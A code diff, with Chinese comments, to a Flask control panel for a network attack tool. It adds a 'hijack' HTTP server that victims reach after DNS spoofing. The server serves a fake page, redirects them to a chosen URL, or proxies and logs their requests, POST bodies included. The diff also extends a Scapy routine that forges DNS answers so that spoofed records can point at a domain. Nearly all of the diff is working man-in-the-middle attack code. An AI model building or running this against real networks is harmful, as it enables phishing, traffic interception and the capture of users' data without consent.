@@ -350,6 +350,218 @@ def stop_auto():
     return True
 
 
+# ---------- 劫持 HTTP 服务器（集成版）----------
+
+_HTTPD = {
+    "running": False,
+    "server": None,
+    "thread": None,
+    "mode": "fake",       # fake / redirect / proxy
+    "redirect": "",
+    "port": 80,
+    "log": [],            # [{t, m, client, host, path}]
+    "error": "",
+}
+
+
+def _httpd_log(method, client, host, path):
+    with LK:
+        _HTTPD["log"].append({
+            "t": time.strftime("%H:%M:%S"),
+            "m": method,
+            "client": client,
+            "host": host,
+            "path": path[:60],
+        })
+        if len(_HTTPD["log"]) > 100:
+            _HTTPD["log"] = _HTTPD["log"][-100:]
+
+
+def _load_index_html():
+    for p in (os.path.join(os.path.dirname(os.path.abspath(__file__)), "..", "index.html"),
+              os.path.join(os.getcwd(), "index.html")):
+        try:
+            with open(p, "rb") as f:
+                return f.read()
+        except Exception:
+            pass
+    return b"<h1>DNS Hijacked</h1>"
+
+
+class _HijackHandler:
+    """会被替换成真正的 BaseHTTPRequestHandler 子类"""
+
+
+def _build_handler():
+    from http.server import BaseHTTPRequestHandler
+    import urllib.request
+    import urllib.error
+
+    class H(BaseHTTPRequestHandler):
+        server_version = "HijackSrv/1.0"
+        protocol_version = "HTTP/1.1"
+
+        def _fake(self):
+            body = _load_index_html()
+            try:
+                self.send_response(200)
+                self.send_header("Content-Type", "text/html; charset=utf-8")
+                self.send_header("Content-Length", str(len(body)))
+                self.send_header("Cache-Control", "no-store")
+                self.end_headers()
+                if self.command != "HEAD":
+                    self.wfile.write(body)
+            except Exception:
+                pass
+
+        def _redirect(self):
+            try:
+                self.send_response(302)
+                self.send_header("Location", _HTTPD["redirect"])
+                self.send_header("Content-Length", "0")
+                self.send_header("Cache-Control", "no-store")
+                self.end_headers()
+            except Exception:
+                pass
+
+        def _proxy(self):
+            host = self.headers.get("Host", "")
+            if not host:
+                return self._fake()
+            url = "http://%s%s" % (host, self.path)
+            try:
+                req = urllib.request.Request(
+                    url,
+                    headers={k: v for k, v in self.headers.items()
+                             if k.lower() not in ("host", "connection", "accept-encoding")},
+                    method=self.command)
+                if self.command in ("POST", "PUT"):
+                    n = int(self.headers.get("Content-Length") or 0)
+                    req.data = self.rfile.read(n) if n else b""
+                with urllib.request.urlopen(req, timeout=10) as rsp:
+                    data = rsp.read()
+                    self.send_response(rsp.status)
+                    for k, v in rsp.headers.items():
+                        if k.lower() in ("transfer-encoding", "connection", "content-length"):
+                            continue
+                        self.send_header(k, v)
+                    self.send_header("Content-Length", str(len(data)))
+                    self.end_headers()
+                    if self.command != "HEAD":
+                        self.wfile.write(data)
+            except Exception:
+                self._fake()
+
+        def _dispatch(self):
+            try:
+                _httpd_log(self.command, self.client_address[0],
+                           self.headers.get("Host", "-"), self.path)
+            except Exception:
+                pass
+            m = _HTTPD["mode"]
+            if m == "redirect" and _HTTPD["redirect"]:
+                self._redirect()
+            elif m == "proxy":
+                self._proxy()
+            else:
+                self._fake()
+
+        do_GET = _dispatch
+        do_HEAD = _dispatch
+        do_POST = _dispatch
+        do_PUT = _dispatch
+
+        def do_CONNECT(self):
+            try:
+                _httpd_log("CONNECT", self.client_address[0],
+                           self.path, self.path)
+                self.send_response(200)
+                self.end_headers()
+            except Exception:
+                pass
+
+        def log_message(self, *a):
+            pass
+
+    return H
+
+
+def start_hijack_server(mode="fake", redirect_to="", port=80):
+    from http.server import ThreadingHTTPServer
+    if _HTTPD["running"]:
+        return False, "已在运行"
+    try:
+        h = _build_handler()
+        srv = ThreadingHTTPServer(("0.0.0.0", int(port)), h)
+        _HTTPD["server"] = srv
+        _HTTPD["mode"] = mode
+        _HTTPD["redirect"] = redirect_to
+        _HTTPD["port"] = int(port)
+        _HTTPD["running"] = True
+        _HTTPD["error"] = ""
+        t = threading.Thread(target=srv.serve_forever, daemon=True)
+        t.start()
+        _HTTPD["thread"] = t
+        return True, ""
+    except Exception as e:
+        _HTTPD["error"] = str(e)[:100]
+        return False, str(e)[:100]
+
+
+def stop_hijack_server():
+    try:
+        if _HTTPD["server"]:
+            _HTTPD["server"].shutdown()
+            _HTTPD["server"].server_close()
+    except Exception:
+        pass
+    _HTTPD["server"] = None
+    _HTTPD["running"] = False
+    return True
+
+
+@app.route("/api/server/start", methods=["POST"])
+def api_server_start():
+    try:
+        d = request.get_json(force=True) or {}
+        mode = d.get("mode", "fake")
+        redirect_to = d.get("redirect", "")
+        port = int(d.get("port", 80))
+        if mode == "redirect" and not redirect_to:
+            return err("跳转模式需要填写目标地址")
+        stop_hijack_server()
+        time.sleep(0.5)
+        okk, e = start_hijack_server(mode, redirect_to, port)
+        if not okk:
+            return err("启动失败: " + e, 500)
+        return ok(mode=mode, port=port, redirect=redirect_to)
+    except Exception as e:
+        return err("server start: " + str(e), 500)
+
+
+@app.route("/api/server/stop", methods=["POST"])
+def api_server_stop():
+    try:
+        stop_hijack_server()
+        return ok()
+    except Exception as e:
+        return err("server stop: " + str(e), 500)
+
+
+@app.route("/api/server/status")
+def api_server_status():
+    with LK:
+        return jsonify({
+            "ok": True,
+            "running": _HTTPD["running"],
+            "mode": _HTTPD["mode"],
+            "redirect": _HTTPD["redirect"],
+            "port": _HTTPD["port"],
+            "error": _HTTPD["error"],
+            "log": _HTTPD["log"][-20:][::-1],
+        })
+
+
 # ---------- 欺骗 ----------
 
 def spoof_loop():
@@ -377,13 +589,41 @@ def dns_match(q):
     return None
 
 
+_IP_RE = re.compile(r"^\d{1,3}(\.\d{1,3}){3}$")
+_DNS_CACHE = {}
+
+
+def resolve_target_ip(target):
+    """把 address 值解析成 IPv4：已经是 IP 就用，是域名就解析成 IP"""
+    t = (target or "").strip()
+    if not t:
+        return None
+    if _IP_RE.match(t):
+        return t
+    now = time.time()
+    c = _DNS_CACHE.get(t)
+    if c and (now - c[1]) < 300:
+        return c[0]
+    try:
+        import socket
+        ip = socket.gethostbyname(t)
+        _DNS_CACHE[t] = (ip, now)
+        return ip
+    except Exception:
+        return None
+
+
 def dns_reply(pkt, qn, fake):
     try:
+        # 支持 address 写域名：自动解析成 IPv4
+        ip = resolve_target_ip(fake)
+        if not ip:
+            return
         resp = (Ether(src=pkt[Ether].dst, dst=pkt[Ether].src) /
                 IP(src=pkt[IP].dst, dst=pkt[IP].src) /
                 UDP(sport=pkt[UDP].dport, dport=pkt[UDP].sport) /
                 DNS(id=pkt[DNS].id, qr=1, aa=1, rd=1, ra=1, qd=pkt[DNS].qd,
-                    an=DNSRR(rrname=qn, type="A", ttl=30, rdata=fake)))
+                    an=DNSRR(rrname=qn, type="A", ttl=30, rdata=ip)))
         sendp(resp, iface=S["npf"], verbose=0)
         with LK:
             S["dns_spoofed"] += 1
